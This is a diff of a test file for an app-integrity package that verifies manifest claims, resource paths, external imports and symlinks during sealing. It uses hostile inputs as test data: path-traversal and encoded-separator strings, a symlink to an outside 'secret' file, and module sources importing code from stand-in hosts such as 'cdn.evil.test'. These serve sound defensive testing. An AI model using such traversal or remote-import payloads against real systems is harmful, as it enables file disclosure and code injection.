@@ -1,10 +1,14 @@
 import { describe, expect, it } from "bun:test"
-import { mkdtemp, mkdir, readFile, rm, writeFile } from "node:fs/promises"
+import { mkdtemp, mkdir, readFile, rm, symlink, writeFile } from "node:fs/promises"
 import { tmpdir } from "node:os"
 import { join } from "node:path"
-import { Effect, Exit } from "effect"
+import { Cause, Effect, Exit } from "effect"
+import { SelfClaimMismatchError } from "@stax/core"
 import {
+  DuplicateCanonicalPathError,
+  InvalidResourcePathError,
   computeSri,
+  normalizeCanonicalResourcePath,
   sealDistDirectory,
   sealHtml,
   sealManifest,
@@ -13,9 +17,11 @@ import {
 } from "./index.ts"
 
 const enc = new TextEncoder()
+const CREATOR = "0x1111111111111111111111111111111111111111"
+const OTHER = "0x2222222222222222222222222222222222222222"
 
 describe("@stax/integrity hard-fail verifier & Vite SRI plugin", () => {
-  it("seals and verifies manifest and all listed resources", async () => {
+  it("seals and verifies manifest (including expectedCreator & expectedAppVersion) and all listed resources", async () => {
     const files = new Map<string, Uint8Array>([
       ["/index.html", enc.encode('<!doctype html><script type="module" src="/assets/app.js"></script>')],
       ["/assets/app.js", enc.encode('export const version = "1.0.0";')],
@@ -26,15 +32,48 @@ describe("@stax/integrity hard-fail verifier & Vite SRI plugin", () => {
     const sealed = await sealManifest(files, {
       appName: "stax-host",
       appVersion: "1.0.0",
+      creator: CREATOR,
       capabilities: ["node:read", "wallet:read"],
     })
 
     expect(sealed.manifestIntegrity.startsWith("sha384-")).toBe(true)
 
+    // Backwards-compatible 3-arg call succeeds
     const verified = await Effect.runPromise(
       verifyManifest(sealed.manifest, "stax-host", sealed.manifestIntegrity),
     )
     expect(verified.appName).toBe("stax-host")
+
+    // Fable M10: 4th-argument options verifies expectedCreator (case-insensitive) & expectedAppVersion
+    const verifiedWithOpts = await Effect.runPromise(
+      verifyManifest(sealed.manifest, "stax-host", sealed.manifestIntegrity, {
+        expectedCreator: CREATOR.toUpperCase(),
+        expectedAppVersion: "1.0.0",
+      }),
+    )
+    expect(verifiedWithOpts.appVersion).toBe("1.0.0")
+
+    // Mismatched expectedCreator -> SelfClaimMismatchError
+    const wrongCreator = await Effect.runPromiseExit(
+      verifyManifest(sealed.manifest, "stax-host", sealed.manifestIntegrity, {
+        expectedCreator: OTHER,
+      }),
+    )
+    expect(Exit.isFailure(wrongCreator)).toBe(true)
+    if (Exit.isFailure(wrongCreator)) {
+      expect(Cause.squash(wrongCreator.cause)).toBeInstanceOf(SelfClaimMismatchError)
+    }
+
+    // Mismatched expectedAppVersion -> SelfClaimMismatchError
+    const wrongVersion = await Effect.runPromiseExit(
+      verifyManifest(sealed.manifest, "stax-host", sealed.manifestIntegrity, {
+        expectedAppVersion: "2.0.0",
+      }),
+    )
+    expect(Exit.isFailure(wrongVersion)).toBe(true)
+    if (Exit.isFailure(wrongVersion)) {
+      expect(Cause.squash(wrongVersion.cause)).toBeInstanceOf(SelfClaimMismatchError)
+    }
 
     for (const [path, bytes] of files) {
       const ok = await Effect.runPromise(verifyResourceBytes(verified, path, bytes))
@@ -52,6 +91,60 @@ describe("@stax/integrity hard-fail verifier & Vite SRI plugin", () => {
       verifyResourceBytes(verified, "/assets/unlisted.js", enc.encode("evil()")),
     )
     expect(Exit.isFailure(unlisted)).toBe(true)
+  })
+
+  it("enforces strict canonical resource paths and rejects duplicate canonical paths (Astra L2)", async () => {
+    expect(normalizeCanonicalResourcePath("assets/app.js")).toBe("/assets/app.js")
+    expect(normalizeCanonicalResourcePath("/assets/app.js")).toBe("/assets/app.js")
+
+    const badPaths = [
+      "",
+      "/",
+      "/assets/",
+      "/../etc/passwd",
+      "/assets/../secret.js",
+      "/assets/./app.js",
+      ".",
+      "..",
+      "/assets//app.js",
+      "//evil.com/app.js",
+      "/assets\\app.js",
+      "/assets%2fapp.js",
+      "/assets%2Fapp.js",
+      "/assets%5capp.js",
+      "/assets/app.js\u0000.png",
+      "/assets/app.js%00",
+      "/assets/app.js?v=1",
+      "/assets/app.js#hash",
+    ]
+    for (const bad of badPaths) {
+      expect(() => normalizeCanonicalResourcePath(bad)).toThrow(InvalidResourcePathError)
+    }
+
+    // Duplicate canonical paths ("app.js" and "/app.js") MUST throw DuplicateCanonicalPathError instead of silently overwriting!
+    await expect(
+      sealManifest(
+        new Map<string, Uint8Array>([
+          ["/index.html", enc.encode("<!doctype html>")],
+          ["app.js", enc.encode("console.log('a')")],
+          ["/app.js", enc.encode("console.log('b')")],
+        ]),
+        { appName: "dup-test", appVersion: "1.0.0", capabilities: [] },
+      ),
+    ).rejects.toBeInstanceOf(DuplicateCanonicalPathError)
+
+    // verifyResourceBytes rejects traversal paths with InvalidResourcePathError
+    const sealed = await sealManifest(
+      { "/index.html": "<!doctype html>", "/assets/app.js": "export const x = 1;" },
+      { appName: "path-test", appVersion: "1.0.0", capabilities: [] },
+    )
+    const travExit = await Effect.runPromiseExit(
+      verifyResourceBytes(sealed.manifest, "/assets/../assets/app.js", enc.encode("export const x = 1;")),
+    )
+    expect(Exit.isFailure(travExit)).toBe(true)
+    if (Exit.isFailure(travExit)) {
+      expect(Cause.squash(travExit.cause)).toBeInstanceOf(InvalidResourcePathError)
+    }
   })
 
   it("fuzz: rejects every single-bit flip across HTML, JS, CSS, and WASM payloads (256 iterations)", async () => {
@@ -90,15 +183,20 @@ describe("@stax/integrity hard-fail verifier & Vite SRI plugin", () => {
     expect(sha256.startsWith("sha256-")).toBe(true)
   })
 
-  it("Vite SRI sealing injects integrity + crossorigin=anonymous, rejects inline scripts, and emits verifiable stax.json", async () => {
+  it("Vite SRI sealing injects integrity + crossorigin=anonymous (even with '>' inside quoted attrs), rejects inline scripts, external JS imports, and dist symlinks (Astra M1 + Fable Low)", async () => {
     const dir = await mkdtemp(join(tmpdir(), "stax-sri-test-"))
     try {
       await mkdir(join(dir, "assets"), { recursive: true })
+      // Fable Low: '>' inside quoted attribute values MUST NOT break SRI tag scanning!
       await writeFile(
         join(dir, "index.html"),
-        '<!doctype html><html><head><link rel="stylesheet" href="/assets/app.css"></head><body><script type="module" src="/assets/app.js"></script></body></html>',
+        '<!doctype html><html><head><link title="1 > 0" rel="stylesheet" href="/assets/app.css"></head><body><script data-expr="a > b" type="module" src="/assets/app.js"></script></body></html>',
       )
-      await writeFile(join(dir, "assets/app.js"), 'console.log("stax verified");')
+      await writeFile(
+        join(dir, "assets/app.js"),
+        'import { helper } from "./chunk.mjs";\n// import "https://commented.invalid/ignored.js"\nconst doc = "https://literal.invalid/ok";\nconsole.log("stax verified", helper, doc);',
+      )
+      await writeFile(join(dir, "assets/chunk.mjs"), "export const helper = 42;\n")
       await writeFile(join(dir, "assets/app.css"), "body{color:#0d1514}")
 
       const sealed = await sealDistDirectory(dir, {
@@ -110,6 +208,8 @@ describe("@stax/integrity hard-fail verifier & Vite SRI plugin", () => {
       const htmlOut = await readFile(join(dir, "index.html"), "utf8")
       expect(htmlOut).toContain('integrity="sha384-')
       expect(htmlOut).toContain('crossorigin="anonymous"')
+      expect(htmlOut).toContain('data-expr="a > b"')
+      expect(htmlOut).toContain('title="1 > 0"')
       expect(htmlOut).toContain('<script type="importmap" data-stax-sri>')
 
       const manifestDisk = JSON.parse(await readFile(join(dir, "stax.json"), "utf8"))
@@ -124,6 +224,52 @@ describe("@stax/integrity hard-fail verifier & Vite SRI plugin", () => {
       expect(() =>
         sealHtml("<html><script>alert(1)</script></html>", { "/index.html": sealed.entrypointIntegrity }),
       ).toThrow(/inline/i)
+
+      // Astra M1a: Unsealed external JS/MJS static import/export specifiers MUST be rejected!
+      const badModuleSources = [
+        'import "https://cdn.evil.test/pwn.js";',
+        'import x from "http://cdn.evil.test/x.js";',
+        'export * from "//cdn.evil.test/reexport.mjs";',
+        'export { a } from "data:text/javascript,export const a = 1";',
+        'const m = import("https://cdn.evil.test/dynamic.js");',
+        'import "ht\\u0074ps://cdn.evil.test/escaped.js";',
+      ]
+      for (const badSrc of badModuleSources) {
+        const extDir = await mkdtemp(join(tmpdir(), "stax-ext-import-"))
+        try {
+          await mkdir(join(extDir, "assets"), { recursive: true })
+          await writeFile(
+            join(extDir, "index.html"),
+            '<!doctype html><script type="module" src="/assets/app.mjs"></script>',
+          )
+          await writeFile(join(extDir, "assets/app.mjs"), badSrc)
+          await expect(
+            sealDistDirectory(extDir, { appName: "ext-test", appVersion: "1.0.0" }),
+          ).rejects.toThrow(/external module specifier/i)
+        } finally {
+          await rm(extDir, { recursive: true, force: true })
+        }
+      }
+
+      // Astra M1b: Symlinks inside dist/ MUST be refused!
+      const symDir = await mkdtemp(join(tmpdir(), "stax-symlink-test-"))
+      const outsideFile = join(tmpdir(), `stax-outside-${Date.now()}.txt`)
+      try {
+        await writeFile(outsideFile, "secret")
+        await mkdir(join(symDir, "assets"), { recursive: true })
+        await writeFile(
+          join(symDir, "index.html"),
+          '<!doctype html><script type="module" src="/assets/app.js"></script>',
+        )
+        await writeFile(join(symDir, "assets/app.js"), 'console.log("ok");')
+        await symlink(outsideFile, join(symDir, "assets/leak.txt"))
+        await expect(
+          sealDistDirectory(symDir, { appName: "sym-test", appVersion: "1.0.0" }),
+        ).rejects.toThrow(/symlink/i)
+      } finally {
+        await rm(symDir, { recursive: true, force: true })
+        await rm(outsideFile, { force: true })
+      }
     } finally {
       await rm(dir, { recursive: true, force: true })
     }
